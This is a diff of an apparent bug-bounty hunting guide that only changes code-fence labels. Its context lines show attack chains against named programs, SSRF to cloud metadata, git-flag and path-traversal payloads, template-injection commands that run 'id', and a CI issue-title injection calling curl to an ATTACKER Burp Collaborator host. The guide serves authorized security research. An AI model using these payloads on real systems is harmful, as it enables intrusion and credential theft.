@@ -151,7 +151,7 @@ When you identify ANY of the following, immediately run PoCs to confirm or deny:
 
 ### Probing Protocol
 
-```
+```text
 1. SEE something interesting (anomaly, different behavior, potential path)
 2. RUN 2-3 quick PoCs to test (different techniques, different payloads)
 3. CONFIRM if it works → escalate to deeper testing
@@ -331,7 +331,7 @@ pay. Chains pay 3-10x more.
 
 ### Cluster Hunt Protocol
 
-```
+```text
 1. CONFIRM A     Verify bug A is real with an HTTP request
 2. MAP SIBLINGS  Find all endpoints in the same controller/module/API group
 3. TEST SIBLINGS Apply the same bug pattern to every sibling
@@ -350,7 +350,7 @@ These are not theoretical. Every chain below was reported, triaged, and paid.
 
 **Source:** Slack #737140 ($0, 866uv), Zomato #771666, New Relic #498052 ($3K)
 
-```
+```text
 1. Find CL.TE desync on subdomain behind Akamai/Cloudflare
 2. Craft smuggled request that forces victim into 301 redirect
 3. Redirect points to Burp Collaborator / attacker server
@@ -366,7 +366,7 @@ hardened than main domain.
 
 **Source:** PayPal #488147 ($18.9K) + #510152 ($20K, 2679uv)
 
-```
+```text
 1. Find unkeyed header (X-Forwarded-Host, X-Original-URL) reflected in response
 2. Poison CDN cache with XSS payload in that header
 3. Cached page served to ANY user visiting paypal.com/signin
@@ -383,7 +383,7 @@ older JS libraries in scope domains.
 **Source:** Shopify #791775 ($0, 1913uv) + #796808 ($0, 894uv) + #910300 ($0,
 559uv)
 
-```
+```text
 1. Create trial account with your email
 2. Change email to victim's email in profile
 3. Confirmation link sent to YOUR email (not victim's)
@@ -399,7 +399,7 @@ older JS libraries in scope domains.
 
 **Source:** Shopify #1087489 ($50K, 1544uv), Starbucks #716292, Snapchat #47
 
-```
+```text
 1. Download target's public app (Electron .asar, Android APK, iOS IPA)
 2. Extract .env or config from packaged app
 3. Find GitHub Personal Access Token
@@ -414,7 +414,7 @@ older JS libraries in scope domains.
 
 **Source:** Shopify #446585 ($11K), Snapchat #530974, Shopify #341876
 
-```
+```text
 1. Find SSRF (file import, image URL fetch, analytics reports)
 2. Access AWS metadata: http://169.254.169.254/latest/meta-data/
 3. Get IAM role credentials from metadata endpoint
@@ -426,7 +426,7 @@ older JS libraries in scope domains.
 
 **Source:** PayPal #925585 ($30K, 933uv), LY Corp #1043385 ($11.5K)
 
-```
+```text
 1. Enumerate target's npm dependencies (package.json, lock files)
 2. Find internal package names (scoped @company/* or custom names)
 3. Check if package exists on public npm registry
@@ -440,7 +440,7 @@ older JS libraries in scope domains.
 
 **Source:** GitLab #658013 ($12K, 777uv), #587854 ($12K, 542uv)
 
-```
+```text
 1. Craft malicious git repository with special filenames
 2. Filename contains git flags: --template=/etc/cron.d/backdoor
 3. Target imports the repository
@@ -452,7 +452,7 @@ older JS libraries in scope domains.
 
 **Source:** X/Twitter #591295 ($20.16K, 1239uv) — Orange Tsai
 
-```
+```text
 1. Monitor for CVE patches on VPN appliances (Pulse Secure, FortiGate)
 2. Wait 30 days for targets to patch
 3. Check if target still vulnerable: pulse_check.py target.com
@@ -470,7 +470,7 @@ VPNs.
 
 **Source:** Snapchat #455645 ($25K, 1185uv)
 
-```
+```text
 1. Find exposed Kubernetes API server (often on non-standard port)
 2. No authentication required
 3. kubectl --server=https://target:6443 get pods
@@ -482,7 +482,7 @@ VPNs.
 
 **Source:** HackerOne #489146 ($0, 1032uv), #792927, #2032716 ($12.5K)
 
-```
+```text
 1. Run GraphQL introspection query
 2. Find user-related types with sensitive fields (email, PII)
 3. Query without authentication or with low-privilege token
@@ -494,7 +494,7 @@ VPNs.
 
 **Source:** GitLab #827052 ($20K, 1500uv), #1132378 ($16K), #743953 ($20K)
 
-```
+```text
 1. Create issue with markdown image reference using path traversal
 2. ![a](/uploads/aaaa...aaa/../../../../../../../../../../etc/passwd)
 3. Move issue to another project
@@ -507,7 +507,7 @@ VPNs.
 
 **Source:** PayPal #739737 ($15.3K, 1408uv)
 
-```
+```text
 1. Trigger security challenge flow on PayPal
 2. Intercept token in the challenge response
 3. Token leaks victim's email AND plaintext password
@@ -534,7 +534,7 @@ Think like the developer who built the feature:
 
 ### Trust Boundary Mapping
 
-```
+```text
 Client → CDN → Load Balancer → App Server → Database
          ^               ^              ^
     Where does app STOP trusting input?
@@ -749,7 +749,7 @@ curl -s "https://hackerone.com/graphql" \
 
 ## Threat Model Template
 
-```
+```text
 TARGET: _______________
 CROWN JEWELS: 1.___ 2.___ 3.___
 ATTACK SURFACE:
@@ -1156,7 +1156,7 @@ cookie theft.
 
 **The PoC pattern (Slack #737140):**
 
-```
+```text
 1. CL.TE desync on slackb.com
 2. Smuggled request forces victim into GET https:// HTTP/1.1
 3. Backend responds with 301 redirect to https://
@@ -1180,7 +1180,7 @@ PayPal's two reports (#488147 + #510152) proved this chain pays $18-20K.
 
 **Attack flow:**
 
-```
+```text
 1. Identify unkeyed header reflected in response
    - X-Forwarded-Host, X-Original-URL, X-Rewrite-URL
    - Test: send request with header=evil.com, check if response changes
@@ -1251,7 +1251,7 @@ PayPal's two reports (#488147 + #510152) proved this chain pays $18-20K.
 
 ### Detection Payloads
 
-```
+```text
 {{7*7}}          → 49 = Jinja2 / Twig / generic
 ${7*7}           → 49 = Freemarker / Pebble / Velocity
 <%= 7*7 %>       → 49 = ERB (Ruby)
@@ -1281,7 +1281,7 @@ ${7*7}           → 49 = Freemarker / Pebble / Velocity
 {{["id"]|filter("system")}}
 ```
 
-```
+```text
 # Freemarker (Java)
 <#assign ex="freemarker.template.utility.Execute"?new()>${ex("id")}
 ```
@@ -1319,7 +1319,7 @@ cat /tmp/subs.txt | dnsx -silent -cname -resp | grep -i "CNAME"
 
 ### Quick-Kill Fingerprints
 
-```
+```text
 "There isn't a GitHub Pages site here"  → GitHub Pages
 "NoSuchBucket"                          → AWS S3
 "No such app"                           → Heroku
@@ -1375,7 +1375,7 @@ each time.
 
 **Attack flow:**
 
-```
+```text
 1. Create trial account with your-controlled email (attacker@test.com)
 2. Go to profile → change email to victim@company.com
 3. Shopify sends confirmation link to YOUR email (not victim's)
@@ -1398,7 +1398,7 @@ each time.
 
 **Attack flow:**
 
-```
+```text
 1. Attacker initiates OAuth flow with victim's email
 2. OAuth provider sends code to victim (if they have access)
 3. OR: Attacker already has OAuth account linked to victim's email
@@ -1497,7 +1497,7 @@ into `run:` blocks via `${{ }}` expressions.
 
 **Taint sources** (attacker-controlled):
 
-```
+```text
 github.event.issue.title / .body
 github.event.pull_request.title / .body / .head.ref
 github.event.comment.body
@@ -1594,7 +1594,7 @@ gh issue create --repo TARGET/REPO --title '"; curl https://ATTACKER.burpcollabo
 
 ### CI/CD A→B Chains
 
-```
+```text
 Expression injection → secret exfiltration → cloud account takeover
 Untrusted checkout → Makefile RCE → deploy key theft → repo takeover
 Artifact poisoning → release binary tampering → supply chain compromise
@@ -1694,7 +1694,7 @@ Read your report as if you're a tired triager at 5pm on a Friday. Does it pass?
 
 ### Gate 0: Reality Check (30 seconds)
 
-```
+```text
 [ ] The bug is real — confirmed with actual HTTP requests, not just code reading
 [ ] The bug is in scope — checked program scope explicitly
 [ ] I can reproduce it from scratch (not just once)
@@ -1703,7 +1703,7 @@ Read your report as if you're a tired triager at 5pm on a Friday. Does it pass?
 
 ### Gate 1: Impact Validation (2 minutes)
 
-```
+```text
 [ ] I can answer: "What can an attacker DO that they couldn't before?"
 [ ] The answer is more than "see non-sensitive data"
 [ ] There's a real victim: another user's data, company's data, financial loss
@@ -1712,7 +1712,7 @@ Read your report as if you're a tired triager at 5pm on a Friday. Does it pass?
 
 ### Gate 2: Deduplication Check (5 minutes)
 
-```
+```text
 [ ] Searched HackerOne Hacktivity for this program + similar bug title
 [ ] Searched GitHub issues for target repo
 [ ] Read the most recent 5 disclosed reports for this program
@@ -1721,7 +1721,7 @@ Read your report as if you're a tired triager at 5pm on a Friday. Does it pass?
 
 ### Gate 3: Report Quality (10 minutes)
 
-```
+```text
 [ ] Title: One sentence, contains vuln class + location + impact
 [ ] Steps to reproduce: Copy-pasteable HTTP request
 [ ] Evidence: Screenshot/video showing actual impact (not just 200 response)
@@ -1746,7 +1746,7 @@ Read your report as if you're a tired triager at 5pm on a Friday. Does it pass?
 
 Every report MUST follow this exact structure. No exceptions.
 
-```
+```text
 # <Target> Vulnerability Report
 ## <Descriptive Vulnerability Name>
 **Severity:** <Critical | High | Medium | Low>
@@ -1808,7 +1808,7 @@ An attacker with <access level> can:
 
 ## Report Title Formula
 
-```
+```text
 [Bug Class] in [Exact Endpoint/Feature] allows [attacker role] to [impact] [victim scope]
 ```
 
@@ -1818,7 +1818,7 @@ customer's invoice data`
 
 ## Impact Statement Formula
 
-```
+```text
 An [attacker with X access level] can [exact action] by [method], resulting in [business harm].
 This requires [prerequisites] and leaves [detection/reversibility].
 ```
@@ -1834,7 +1834,7 @@ This requires [prerequisites] and leaves [detection/reversibility].
 
 ## The 60-Second Pre-Submit Checklist
 
-```
+```text
 [ ] Title follows formula: [Class] in [endpoint] allows [actor] to [impact]
 [ ] First sentence states exact impact in plain English
 [ ] Steps to Reproduce has exact HTTP request (copy-paste ready)
